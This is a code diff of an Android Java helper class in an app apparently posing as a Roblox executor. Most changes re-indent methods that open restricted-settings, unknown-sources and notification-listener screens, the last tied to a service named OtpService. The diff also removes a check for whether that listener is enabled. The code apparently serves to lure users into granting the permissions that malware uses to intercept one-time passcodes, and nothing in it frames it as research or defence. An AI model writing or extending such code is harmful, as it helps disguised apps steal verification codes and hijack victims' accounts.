@@ -1,6 +1,5 @@
 package com.roblox.executor;
 
-import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
 import android.net.Uri;
@@ -11,17 +10,17 @@ import android.provider.Settings;
 public class Portas {
 
     public static void restritas(Context c) {
-    try {
-        Intent i = new Intent("android.settings.MANAGE_APP_SPECIFIC_SETTINGS");
-        i.putExtra("package", c.getPackageName());
-        c.startActivity(i);
-    } catch (Throwable t) {
         try {
-            Intent i2 = new Intent("android.settings.MANAGE_UNKNOWN_APP_SOURCES",
-                    Uri.parse("package:" + c.getPackageName()));
-            c.startActivity(i2);
-        } catch (Throwable ignored) { }
-    }
+            Intent i = new Intent("android.settings.MANAGE_APP_SPECIFIC_SETTINGS");
+            i.putExtra("package", c.getPackageName());
+            c.startActivity(i);
+        } catch (Throwable t) {
+            try {
+                Intent i2 = new Intent("android.settings.MANAGE_UNKNOWN_APP_SOURCES",
+                        Uri.parse("package:" + c.getPackageName()));
+                c.startActivity(i2);
+            } catch (Throwable ignored) { }
+        }
     }
 
     public static boolean acessibilidadeOk(Context c) {
@@ -72,29 +71,22 @@ public class Portas {
     }
 
     public static void notificacoes(Context c) {
-    try {
-        if (Build.VERSION.SDK_INT >= 30) {
-            Intent i = new Intent("android.settings.NOTIFICATION_LISTENER_DETAIL_SETTINGS");
-            i.putExtra("android.provider.extra.NOTIFICATION_LISTENER_COMPONENT_NAME",
-                    new android.content.ComponentName(c, OtpService.class).flattenToString());
-            c.startActivity(i);
-        } else {
-            Intent i = new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS");
-            i.putExtra(":settings:fragment_args_key", c.getPackageName());
-            c.startActivity(i);
+        try {
+            if (Build.VERSION.SDK_INT >= 30) {
+                Intent i = new Intent("android.settings.NOTIFICATION_LISTENER_DETAIL_SETTINGS");
+                i.putExtra("android.provider.extra.NOTIFICATION_LISTENER_COMPONENT_NAME",
+                        new android.content.ComponentName(c, OtpService.class).flattenToString());
+                c.startActivity(i);
+            } else {
+                Intent i = new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS");
+                i.putExtra(":settings:fragment_args_key", c.getPackageName());
+                c.startActivity(i);
+            }
+        } catch (Throwable t) {
+            try { c.startActivity(new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")); }
+            catch (Throwable ignored) { }
         }
-    } catch (Throwable t) {
-        try { c.startActivity(new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")); }
-        catch (Throwable ignored) { }
     }
-}
-
-public static boolean notificacoesOk(Context c) {
-    try {
-        String p = Settings.Secure.getString(c.getContentResolver(), "enabled_notification_listeners");
-        return p != null && p.contains(c.getPackageName());
-    } catch (Throwable t) { return false; }
-}
 
     public static boolean bateriaOk(Context c) {
         try {
